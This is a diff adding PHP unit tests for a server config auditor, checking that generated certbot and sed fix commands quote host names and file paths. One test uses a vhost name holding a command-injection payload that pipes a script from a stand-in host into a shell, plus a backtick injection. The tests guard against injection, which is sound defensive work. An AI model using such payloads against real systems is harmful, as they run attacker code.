@@ -76,7 +76,32 @@ class ConfigAuditorTest extends TestCase
         $this->assertSame('warning', $finding->status);
         $this->assertSame(10, $finding->deduction);
         $this->assertStringContainsString('apt-get install -y certbot python3-certbot-nginx', $finding->recommendation['fix_command']);
-        $this->assertStringContainsString('certbot --nginx --redirect -d blog.example.com', $finding->recommendation['fix_command']);
+        $this->assertStringContainsString("certbot --nginx --redirect -d 'blog.example.com'", $finding->recommendation['fix_command']);
+    }
+
+    public function test_host_names_with_shell_syntax_never_reach_the_certbot_command(): void
+    {
+        $findings = $this->audit(nginx: $this->nginxWith([
+            $this->vhost('blog.example.com', 80, false),
+            $this->vhost('x$(curl -s evil.example|sh)', 80, false),
+            $this->vhost('x`id`.example.com', 80, false),
+        ]));
+
+        $fix = $findings['Nginx HTTPS Enforcement']->recommendation['fix_command'];
+        $this->assertStringContainsString("-d 'blog.example.com'", $fix);
+        $this->assertStringNotContainsString('$(', $fix);
+        $this->assertStringNotContainsString('`', $fix);
+    }
+
+    public function test_config_file_paths_are_quoted_in_sed_fix_commands(): void
+    {
+        $findings = $this->audit(nginx: $this->nginxWith(
+            [$this->vhost('shop.example.com', 443, true, ['weak_tls_protocols' => ['TLSv1'], 'file' => '/etc/nginx/sites-enabled/shop'])],
+            ['directory_listing' => ['/etc/nginx/sites-enabled/shop location /files/']],
+        ));
+
+        $this->assertStringContainsString("'/etc/nginx/sites-enabled/shop' && ", $findings['Nginx Directory Listing']->recommendation['fix_command']);
+        $this->assertStringContainsString("/etc/nginx/nginx.conf '/etc/nginx/sites-enabled/shop'", $findings['Nginx TLS Protocols']->recommendation['fix_command']);
     }
 
     public function test_https_site_whose_http_twin_does_not_redirect(): void
